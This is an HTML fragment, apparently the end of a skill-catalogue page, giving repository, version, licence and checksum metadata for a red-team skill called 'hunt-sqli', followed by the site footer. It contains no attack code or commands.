+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-sqli">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-sqli</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 9363fac2f859bbcbff502bfb06819437c5a1c092b59d697cc1f37f32b37390be</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
